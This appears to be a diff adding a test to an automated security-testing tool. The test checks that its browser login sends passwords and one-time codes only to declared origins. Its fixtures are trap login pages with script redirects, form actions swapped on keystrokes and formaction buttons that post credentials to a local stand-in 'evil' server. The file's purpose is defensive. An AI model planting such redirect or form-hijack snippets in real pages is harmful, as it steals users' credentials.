@@ -29,7 +29,7 @@ from airaider.config import load_settings
 from airaider.core import runner
 from airaider.report.state import ReportState, set_global_report_state
 from tests.auth_app import PASSWORDS, SEED, AuthApp
-from tests.slow_login_app import SlowLoginApp
+from tests.slow_login_app import _FIELDS, PageApp, SlowLoginApp
 
 
 if TYPE_CHECKING:
@@ -356,6 +356,7 @@ async def _in_sandbox(
     app: AuthApp,
     kind: str,
     work: Callable[[SandboxAuth], Awaitable[None]],
+    text: str = SLOW,
 ) -> None:
     monkeypatch.chdir(tmp_path)
     monkeypatch.setattr(factory, "_EXTRA_TOOLS", [])
@@ -363,7 +364,7 @@ async def _in_sandbox(
     monkeypatch.setenv("PW_ALICE", PASSWORDS["alice"])
     monkeypatch.setenv("SEED", SEED)
     profile = tmp_path / "auth.yaml"
-    profile.write_text(SLOW.format(url=app.url, kind=kind), encoding="utf-8")
+    profile.write_text(text.format(url=app.url, kind=kind), encoding="utf-8")
     site = app.url.replace("127.0.0.1", "host.docker.internal")
     target = {"type": "web_application", "details": {"target_url": site}, "original": app.url}
     activate_auth(
@@ -470,3 +471,112 @@ async def test_cancel_while_waiting_closes_the_real_browser(
             assert ".browser.json" not in text
 
         await _in_sandbox(tmp_path, monkeypatch, app, "redirect", work)
+
+
+#: Login pages that would hand the password, or the code, to somebody else.
+_FORM = f'<form id="f" method="post" action="{{action}}">{_FIELDS}</form>'
+_TRAPS = {
+    # Leaves by script while the login waits for the form.
+    "sso": "<p>Redirecting</p><script>setTimeout(() => location = '{evil}/login', 1500)</script>",
+    # Leaves as soon as the user name is typed.
+    "realm": _FORM.format(action="/realm")
+    + "<script>f.email.addEventListener('input', () => location = '{evil}/login')</script>",
+    "action": _FORM.format(action="{evil}/login"),
+    "formaction": _FORM.format(action="/formaction").replace(
+        "<button ", '<button formaction="{evil}/login" '
+    ),
+    # Changes its address when the password is typed.
+    "switch": _FORM.format(action="/switch")
+    + "<script>f.pw.addEventListener('input', () => f.action = '{evil}/login')</script>",
+    # The page with the field for the code leaves while the command for the code runs.
+    "code": _FORM.format(action="/code"),
+    "POST /code": '<form method="post" action="/code"><input name="code"></form>'
+    "<script>setTimeout(() => location = '{evil}/login', 1500)</script>",
+    "comment": _FORM.format(action="/comment")
+    + '<form method="post" action="/public"><textarea name="text"></textarea>'
+    '<input name="visible"><button name="send">Send</button></form>',
+}
+_TRAP_PROFILE = """
+version: 1
+origin: {url}
+check: {{url: /me, text: Signed in}}
+max_login_attempts: 2
+identities:
+  dash:
+    role: customer
+    auth: {{method: browser, login_url: /login, username: alice, password: "env:PW_ALICE"}}
+""" + "".join(
+    f"""  {name}:
+    role: customer
+    auth: {{{{method: browser, login_url: /{name.partition("-")[0]}, username: {name},
+           password: "env:PW_TRAP",
+           otp_command: {{{{command: [sh, -c, "sleep 4; echo 424242"]}}}}}}}}
+"""
+    for name in (
+        "sso", "realm", "action", "formaction", "switch", "code", "comment", "comment-input",
+        "comment-button",
+    )
+)  # fmt: skip
+
+
+async def test_secrets_reach_only_declared_origins_and_the_login_form_in_a_real_browser(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    password = "Passw0rd-trap-7"
+    monkeypatch.setenv("PW_TRAP", password)
+    monkeypatch.setitem(PASSWORDS, "alice", "--json")  # an option of the browser tool
+    public = {**SELECTORS, "submit": "button[name=send]"}
+    chosen = {
+        "code": {**SELECTORS, "otp": "input[name=code]"},
+        "comment": {**public, "password": "textarea[name=text]"},
+        "comment-input": {**public, "password": "input[name=visible]"},
+        "comment-button": public,
+    }
+    messages: dict[str, str] = {}
+    attempts: dict[str, int] = {}
+    lines: list[str] = []
+    with PageApp() as app, PageApp() as evil:
+        # The other site offers the same fields, so that nothing but its origin protects.
+        evil.pages["/login"] = _FORM.format(action="/login") + '<input name="code">'
+        there = evil.url.replace("127.0.0.1", "host.docker.internal")
+        for path, page in _TRAPS.items():
+            key = path if path.startswith("POST ") else f"/{path}"
+            app.pages[key] = page.replace("{evil}", there)
+
+        async def work(sandbox: SandboxAuth) -> None:
+            run = sandbox._run
+
+            async def note(*command: str, **options: Any) -> str:
+                lines.append(" ".join(command))
+                return await run(*command, **options)
+
+            monkeypatch.setattr(sandbox, "_run", note)
+            await sandbox.browser_login("dash", SELECTORS)
+            for name in sandbox.manager.states:
+                if name in ("dash", "anonymous"):
+                    continue
+                started = time.monotonic()
+                with pytest.raises(IdentityUnavailableError) as failed:
+                    await sandbox.browser_login(name, chosen.get(name, SELECTORS))
+                messages[name] = str(failed.value)
+                attempts[name] = sandbox.manager.state(name).failed_attempts
+                taken = time.monotonic() - started
+                print(f"{name}: {taken:.1f} s, {attempts[name]}, {messages[name]}")  # noqa: T201
+
+        await _in_sandbox(tmp_path, monkeypatch, app, "", work, _TRAP_PROFILE)
+        assert evil.posts == []
+        # Only the page with the code got its own password.
+        assert app.posts == [("/code", {"email": "code", "pw": password})]
+        elsewhere = evil.url.replace("127.0.0.1", "localhost")  # a name for this machine
+        for name in ("sso", "realm", "code"):
+            assert f"the browser is on {elsewhere}, which is not a declared" in messages[name]
+        for name in ("action", "formaction", "switch"):
+            assert f"posts to {elsewhere}, which is not a declared" in messages[name]
+        assert all("auth_origin" in messages[name] for name in messages if "comment" not in name)
+    assert "password selector does not lead" in messages["comment"]
+    assert "password selector does not lead" in messages["comment-input"]
+    assert "not in the form of the password" in messages["comment-button"]
+    assert attempts == {name: int(name in ("switch", "code")) for name in messages}
+    assert len(messages) == 9
+    assert lines
+    assert not [line for line in lines if password in line or "424242" in line]
